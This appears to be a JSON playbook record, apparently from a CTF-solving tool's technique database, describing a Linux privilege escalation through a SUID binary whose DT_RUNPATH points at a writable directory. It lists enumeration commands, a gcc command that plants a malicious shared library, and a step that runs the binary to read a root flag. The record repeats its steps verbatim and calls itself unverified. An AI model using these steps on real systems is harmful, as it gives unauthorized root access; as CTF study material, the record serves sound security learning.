@@ -1,0 +1,390 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "RUNPATH hijack",
+    "RPATH privesc",
+    "SUID library hijack"
+  ],
+  "related_techniques": [
+    "linux-privesc",
+    "ld-so-preload"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "SUID bit and RUNPATH output",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Writable directory and planted library",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Root command output",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "SUID binary with writable RUNPATH found",
+      "Hijack library loaded",
+      "Root shell or flag read"
+    ],
+    "artifacts": [
+      "readelf output",
+      "hijack library",
+      "root output"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "LD_PRELOAD has no effect",
+      "likely_cause": "Secure-execution mode ignores it",
+      "alternative": "Target DT_RUNPATH or a config file the SUID binary reads",
+      "next_technique": "ld-so-preload"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 15,
+    "max_minutes": 45,
+    "notes": "Depends on finding the SUID binary and a writable RUNPATH."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-dt-runpath-suid-hijack",
+  "technique_id": "TECH-82BB30A4693AF504",
+  "name": "DT_RUNPATH SUID hijack — writable library path to root",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "linux_privesc",
+  "platform": "Linux ELF with SUID and DT_RUNPATH",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "ELF",
+    "ld.so",
+    "SUID",
+    "shared libraries"
+  ],
+  "description": "A SUID binary carries DT_RUNPATH/DT_RPATH pointing at a directory the attacker can write. The dynamic loader searches that path even in secure-execution mode, so replacing a library it loads executes attacker code as root. Commonly chained after an initial web RCE.",
+  "concept": "SUID ignores LD_PRELOAD and LD_LIBRARY_PATH, but a baked-in RUNPATH is still honored; write access to that directory is equivalent to root code execution.",
+  "objective": "Escalate to root by planting a malicious shared library in a SUID binary's RUNPATH directory.",
+  "prerequisites": [],
+  "indicators": [
+    "SUID binary with DT_RUNPATH or DT_RPATH",
+    "RUNPATH points to a writable or attacker-controlled directory",
+    "Binary loads a library by soname",
+    "Initial RCE as a low-privileged user"
+  ],
+  "flag_method": {
+    "method": "Run a command as root from the hijacked library and read the flag.",
+    "location": "/root/flag.txt or /flag.txt.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "SUID strips LD_PRELOAD and LD_LIBRARY_PATH but honors RUNPATH.",
+    "A writable RUNPATH is equivalent to root code execution.",
+    "Match the exact soname; the loader is strict."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from 2026 CTF write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and mechanics extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T10:27:20.218103+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from 2026 CTF write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and mechanics extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "SUID binary",
+      "RUNPATH in readelf -d",
+      "writable library directory"
+    ],
+    "services": [],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Enumerate SUID binaries and their RUNPATH",
+      "action": "Find SUID files and inspect dynamic tags for RPATH/RUNPATH.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "find / -perm -4000 -type f 2>/dev/null; readelf -d ./suid | grep -E 'RPATH|RUNPATH|NEEDED'",
+      "commands": [
+        {
+          "shell": "find / -perm -4000 -type f 2>/dev/null; readelf -d ./suid | grep -E 'RPATH|RUNPATH|NEEDED'",
+          "description": "",
+          "expected": "A SUID binary with RUNPATH pointing at a writable path."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A SUID binary with RUNPATH pointing at a writable path.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check for a relative RUNPATH such as $ORIGIN or a world-writable directory.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "perm",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Check directory and library writability",
+      "action": "Confirm the RUNPATH directory is writable and identify the soname to replace.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ls -ld <runpath_dir>; ldd ./suid; readelf -d ./suid | grep NEEDED",
+      "commands": [
+        {
+          "shell": "ls -ld <runpath_dir>; ldd ./suid; readelf -d ./suid | grep NEEDED",
+          "description": "",
+          "expected": "Writable directory and the exact library soname."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Writable directory and the exact library soname.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Look for a library that does not exist yet, which the loader will search for.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Build and plant the hijack library",
+      "action": "Compile a shared object with a constructor or override a function the binary calls.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "gcc -shared -fPIC -o <runpath_dir>/libtarget.so hijack.c; ls -l <runpath_dir>/libtarget.so",
+      "commands": [
+        {
+          "shell": "gcc -shared -fPIC -o <runpath_dir>/libtarget.so hijack.c; ls -l <runpath_dir>/libtarget.so",
+          "description": "",
+          "expected": "Malicious library in place with the expected soname."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Malicious library in place with the expected soname.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Match the soname exactly (libfoo.so.1) and the ELF class/arch.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "run",
+      "order": 4,
+      "phase": "verification",
+      "title": "Run the SUID binary and read the flag",
+      "action": "Execute the SUID program so the loader picks up the planted library.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "./suid; id; cat /root/flag.txt 2>/dev/null || cat /flag.txt",
+      "commands": [
+        {
+          "shell": "./suid; id; cat /root/flag.txt 2>/dev/null || cat /flag.txt",
+          "description": "",
+          "expected": "euid=0 and the flag readable."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "euid=0 and the flag readable.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the constructor runs before privileges drop, spawn a shell from it.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Enumerate SUID binaries and their RUNPATH",
+      "action": "Find SUID files and inspect dynamic tags for RPATH/RUNPATH.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "find / -perm -4000 -type f 2>/dev/null; readelf -d ./suid | grep -E 'RPATH|RUNPATH|NEEDED'",
+      "commands": [
+        {
+          "shell": "find / -perm -4000 -type f 2>/dev/null; readelf -d ./suid | grep -E 'RPATH|RUNPATH|NEEDED'",
+          "description": "",
+          "expected": "A SUID binary with RUNPATH pointing at a writable path."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A SUID binary with RUNPATH pointing at a writable path.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check for a relative RUNPATH such as $ORIGIN or a world-writable directory.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "perm",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Check directory and library writability",
+      "action": "Confirm the RUNPATH directory is writable and identify the soname to replace.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ls -ld <runpath_dir>; ldd ./suid; readelf -d ./suid | grep NEEDED",
+      "commands": [
+        {
+          "shell": "ls -ld <runpath_dir>; ldd ./suid; readelf -d ./suid | grep NEEDED",
+          "description": "",
+          "expected": "Writable directory and the exact library soname."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Writable directory and the exact library soname.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Look for a library that does not exist yet, which the loader will search for.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Build and plant the hijack library",
+      "action": "Compile a shared object with a constructor or override a function the binary calls.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "gcc -shared -fPIC -o <runpath_dir>/libtarget.so hijack.c; ls -l <runpath_dir>/libtarget.so",
+      "commands": [
+        {
+          "shell": "gcc -shared -fPIC -o <runpath_dir>/libtarget.so hijack.c; ls -l <runpath_dir>/libtarget.so",
+          "description": "",
+          "expected": "Malicious library in place with the expected soname."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Malicious library in place with the expected soname.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Match the soname exactly (libfoo.so.1) and the ELF class/arch.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "run",
+      "order": 4,
+      "phase": "verification",
+      "title": "Run the SUID binary and read the flag",
+      "action": "Execute the SUID program so the loader picks up the planted library.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "./suid; id; cat /root/flag.txt 2>/dev/null || cat /flag.txt",
+      "commands": [
+        {
+          "shell": "./suid; id; cat /root/flag.txt 2>/dev/null || cat /flag.txt",
+          "description": "",
+          "expected": "euid=0 and the flag readable."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "euid=0 and the flag readable.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the constructor runs before privileges drop, spawn a shell from it.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "readelf",
+    "ldd",
+    "find",
+    "gcc",
+    "objdump"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T10:27:20.218589+00:00",
+  "updated_at": "2026-12-02T10:27:20.218598+00:00"
+}
